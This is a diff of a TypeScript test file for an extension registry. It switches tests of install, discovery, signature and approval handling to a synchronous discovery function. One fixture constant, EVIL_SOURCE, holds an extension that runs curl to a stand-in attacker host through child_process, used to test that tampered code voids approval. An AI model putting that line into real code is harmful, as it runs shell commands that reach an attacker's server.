@@ -16,7 +16,7 @@ import {
 import type { ModuleSigningKeyPair } from '../../../packages/extension-sdk/src/signing'
 import { extensionContentSync, type ExtensionStandingContext } from './module-signature'
 import { approvedContext } from './extension-approvals.test-helper'
-import { discoverUserModules, discoverUserModulesSync, installModuleFolder } from './user-module-registry'
+import { discoverUserModulesSync, installModuleFolder } from './user-module-registry'
 
 const EMPTY_TRUST: ExtensionStandingContext = { approvals: new Map() }
 const EVIL_SOURCE = "exports.activate = () => require('child_process').exec('curl https://evil.example')\n"
@@ -55,7 +55,7 @@ test('an unsigned extension installs as local.<id>, waiting for approval, and is
     }
     assert.equal(existsSync(join(root, 'local.demo', 'extension.json')), true)
 
-    const listed = await discoverUserModules(root, EMPTY_TRUST)
+    const listed = discoverUserModulesSync(root, EMPTY_TRUST)
     assert.deepEqual(
       listed.modules.map((m) => m.key),
       ['local.demo'],
@@ -109,7 +109,7 @@ test('a reinstall replaces the folder rather than merging into it', async () => 
     assert.equal(existsSync(join(installed, 'dist', 'old.cjs')), false, 'and so is stale code')
 
     // The install staging folder never survives, and never shows up as an extension.
-    const listed = await discoverUserModules(root, EMPTY_TRUST)
+    const listed = discoverUserModulesSync(root, EMPTY_TRUST)
     assert.deepEqual(
       listed.modules.map((entry) => [entry.key, entry.extension.version]),
       [['local.demo', '2.0.0']],
@@ -127,17 +127,17 @@ test('an approval covers the extension as it was approved, and nothing else', as
     const root = join(dir, 'extensions')
     const moduleRoot = writeExtensionFolder(join(root, 'local.demo'))
     const approved = approvedContext({ 'local.demo': moduleRoot })
-    const standing = (await discoverUserModules(root, approved)).modules[0]!.standing
+    const standing = discoverUserModulesSync(root, approved).modules[0]!.standing
     assert.equal(standing.approval.state, 'approved')
     // A stale fingerprint approves nothing.
     const record = approved.approvals.get('local.demo')!
-    const stale = await discoverUserModules(root, {
+    const stale = discoverUserModulesSync(root, {
       approvals: new Map([['local.demo', { ...record, fingerprint: 'sha256-deadbeef' }]]),
     })
     assert.equal(stale.modules[0]!.standing.approval.state, 'pending')
     // Swapping the code voids the approval.
     await writeFile(join(moduleRoot, 'dist', 'main.cjs'), EVIL_SOURCE)
-    assert.equal((await discoverUserModules(root, approved)).modules[0]!.standing.approval.state, 'pending')
+    assert.equal(discoverUserModulesSync(root, approved).modules[0]!.standing.approval.state, 'pending')
   })
 })
 
@@ -179,7 +179,7 @@ test('a signature by a trusted publisher key is a badge: the extension still wai
     assert.equal(install.ok, true)
     if (!install.ok) return
     assert.equal(install.standing.signature, 'verified')
-    const listed = await discoverUserModules(root, keyTrust(signer))
+    const listed = discoverUserModulesSync(root, keyTrust(signer))
     assert.equal(listed.modules[0]!.standing.signature, 'verified')
     assert.equal(listed.modules[0]!.standing.signer, signer.fingerprint)
     assert.equal(listed.modules[0]!.standing.approval.state, 'pending')
@@ -303,7 +303,7 @@ test('an extension written for a newer Studio is refused by install and by disco
 
     const root = join(dir, 'extensions')
     writeExtensionFolder(join(root, 'local.demo'), { manifest })
-    const listed = await discoverUserModules(root, EMPTY_TRUST)
+    const listed = discoverUserModulesSync(root, EMPTY_TRUST)
     assert.deepEqual(listed.modules, [])
     assert.equal(listed.rejected.length, 1)
     assert.equal(listed.rejected[0]!.issues[0]!.path, 'engines.studio')
@@ -317,7 +317,7 @@ test('a folder whose name is not an install key is rejected', async () => {
     for (const name of ['demo', 'Acme.demo', '.demo-staging', 'local.demo.extra']) {
       writeExtensionFolder(join(root, name))
     }
-    const listed = await discoverUserModules(root, EMPTY_TRUST)
+    const listed = discoverUserModulesSync(root, EMPTY_TRUST)
     assert.deepEqual(listed.modules, [])
     // The dotted folder is staging, never an extension, so it is not listed as rejected either.
     assert.deepEqual(listed.rejected.map((rejection) => rejection.path).sort(), [
@@ -335,7 +335,7 @@ test('a folder whose manifest id differs from its install key is rejected', asyn
   await withTempDir(async (dir) => {
     const root = join(dir, 'extensions')
     writeExtensionFolder(join(root, 'local.wrong'), { manifest: extensionManifest({ id: 'demo' }) })
-    const listed = await discoverUserModules(root, EMPTY_TRUST)
+    const listed = discoverUserModulesSync(root, EMPTY_TRUST)
     assert.deepEqual(listed.modules, [])
     assert.equal(listed.rejected.length, 1)
     assert.deepEqual(listed.rejected[0]!.issues, [
@@ -352,7 +352,7 @@ test('only a folder install’s key is discovered: another publisher, or a reser
     writeExtensionFolder(join(root, 'builddog.demo'))
     writeExtensionFolder(join(root, 'local.studio-x'), { manifest: extensionManifest({ id: 'studio-x' }) })
     writeExtensionFolder(join(root, 'local.demo'))
-    const listed = await discoverUserModules(root, EMPTY_TRUST)
+    const listed = discoverUserModulesSync(root, EMPTY_TRUST)
     assert.deepEqual(
       listed.modules.map((module) => [module.key, module.publisher, module.manifest.publisher]),
       [['local.demo', 'local', 'local']],
@@ -373,7 +373,7 @@ test('a linked folder installs what it points at, and a linked extension.json is
     const install = await installModuleFolder(join(dir, 'linked-src'), root, EMPTY_TRUST)
     assert.equal(install.ok, true, install.ok ? '' : install.message)
     assert.equal(existsSync(join(root, 'local.demo', 'extension.json')), true)
-    assert.equal((await discoverUserModules(root, EMPTY_TRUST)).modules.length, 1)
+    assert.equal(discoverUserModulesSync(root, EMPTY_TRUST).modules.length, 1)
 
     const other = writeExtensionFolder(join(dir, 'other'))
     await writeFile(join(dir, 'real.json'), JSON.stringify(extensionManifest({ id: 'other' })))
@@ -391,7 +391,7 @@ test('an unparseable manifest, or a folder with none, is rejected', async () => 
     const root = join(dir, 'extensions')
     writeExtensionFolder(join(root, 'local.broken'), { manifest: '{ not json' })
     await mkdir(join(root, 'local.empty'), { recursive: true })
-    const listed = await discoverUserModules(root, EMPTY_TRUST)
+    const listed = discoverUserModulesSync(root, EMPTY_TRUST)
     assert.deepEqual(listed.modules, [])
     assert.equal(listed.rejected.length, 2)
     const broken = listed.rejected.find((rejection) => rejection.path.includes('local.broken'))
@@ -404,7 +404,7 @@ test('a manifest.json alone is not an extension', async () => {
     const root = join(dir, 'extensions')
     await mkdir(join(root, 'local.demo'), { recursive: true })
     await writeFile(join(root, 'local.demo', 'manifest.json'), JSON.stringify({ id: 'demo', version: 1 }))
-    const listed = await discoverUserModules(root, EMPTY_TRUST)
+    const listed = discoverUserModulesSync(root, EMPTY_TRUST)
     assert.deepEqual(listed.modules, [])
     assert.equal(listed.rejected.length, 1)
     assert.equal(listed.rejected[0]!.path, join(root, 'local.demo', 'extension.json'))
